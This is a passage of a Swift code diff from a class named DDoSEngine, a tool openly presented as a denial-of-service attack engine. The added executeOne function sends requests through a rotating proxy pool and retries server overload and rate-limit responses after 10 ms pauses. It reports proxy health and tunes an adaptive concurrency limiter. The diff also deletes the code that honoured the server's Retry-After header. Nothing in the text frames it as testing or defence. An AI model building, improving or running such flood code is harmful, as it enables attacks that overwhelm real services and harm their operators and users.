-                                error: finalErr?.rawValue, httpVersion: finalVersion),
-                       ok: ok, bytes: finalBytes, ms: finalMs, err: finalErr)
         }
+    }
+
+    private nonisolated static func executeOne(ctx: AttackContext,
+                                               req: URLRequest,
+                                               session: URLSession,
+                                               proxy: ProxyConfig?,
+                                               key: String,
+                                               method: String,
+                                               url: URL) async {
+        var attempt = 0
+        var finalCode = 0
+        var finalBytes = 0
+        var finalMs = 0
+        var finalErr: DDoSErrorKind?
+        var finalVersion: String?
+        let t0 = Date()
+        var cancelled = false
+
+        while attempt <= ctx.retryMax {
+            if Task.isCancelled { cancelled = true; break }
+            do {
+                let result = try await DDoSEngine.execute(req: req, session: session)
+                let ms = Int(Date().timeIntervalSince(t0) * 1000)
+                let code = result.response?.statusCode ?? 0
+                finalCode = code; finalBytes = result.bytes; finalMs = ms
+                finalVersion = result.httpVersion
+                if (200...399).contains(code) {
+                    finalErr = nil
+                    break
+                } else if code == 429 {
+                    finalErr = .http429
+                    if attempt < ctx.retryMax {
+                        try? await Task.sleep(nanoseconds: 10_000_000)
+                    }
+                } else if code >= 500 {
+                    finalErr = .http5xx
+                    if attempt < ctx.retryMax {
+                        try? await Task.sleep(nanoseconds: 10_000_000)
+                    }
+                } else if code >= 400 {
+                    finalErr = .http4xx
+                    break
+                } else {
+                    finalErr = .other
+                    break
+                }
+            } catch {
+                if Task.isCancelled { cancelled = true; break }
+                let ms = Int(Date().timeIntervalSince(t0) * 1000)
+                finalMs = ms; finalCode = 0; finalBytes = 0
+                finalErr = classify(error)
+                if attempt < ctx.retryMax {
+                    try? await Task.sleep(nanoseconds: 10_000_000)
+                }
+            }
+            attempt += 1
+        }
+
+        ctx.limiter.release()
+
+        if cancelled {
+            if let proxy { ctx.pool.reportFailure(proxy, hard: false) }
+            return
+        }
+
+        let ok = finalErr == nil && (200...399).contains(finalCode)
+        if ok {
+            if let proxy { ctx.pool.reportSuccess(proxy, latencyMs: finalMs) }
+            if ctx.useAdaptive { ctx.limiter.report(success: true) }
+        } else {
+            if let proxy {
+                let hard = (finalErr == .proxy || finalErr == .timeout || finalErr == .refused)
+                ctx.pool.reportFailure(proxy, hard: hard)
+            }
+            if ctx.useAdaptive { ctx.limiter.report(success: false) }
+        }
+        ctx.record(LogEntry(ts: Date(), method: method,
+                            path: url.path, proxy: key,
+                            status: finalCode, ms: finalMs, bytes: finalBytes,
+                            error: finalErr?.rawValue, httpVersion: finalVersion),
+                   ok: ok, bytes: finalBytes, ms: finalMs, err: finalErr)
     }
 
     private nonisolated static func execute(req: URLRequest, session: URLSession)
@@ -1198,16 +1441,6 @@ final class DDoSEngine: ObservableObject {
         } onCancel: {
             task.cancel()
         }
-    }
-
-    private nonisolated static func parseRetryAfter(_ resp: HTTPURLResponse?) -> TimeInterval? {
-        guard let str = resp?.value(forHTTPHeaderField: "Retry-After") else { return nil }
-        if let s = TimeInterval(str) { return s }
-        let df = DateFormatter()
-        df.locale = Locale(identifier: "en_US_POSIX")
-        df.dateFormat = "EEE, dd MMM yyyy HH:mm:ss zzz"
-        if let d = df.date(from: str) { return Swift.max(0, d.timeIntervalSinceNow) }
-        return nil
     }
 
     private nonisolated static func classify(_ e: Error) -> DDoSErrorKind {
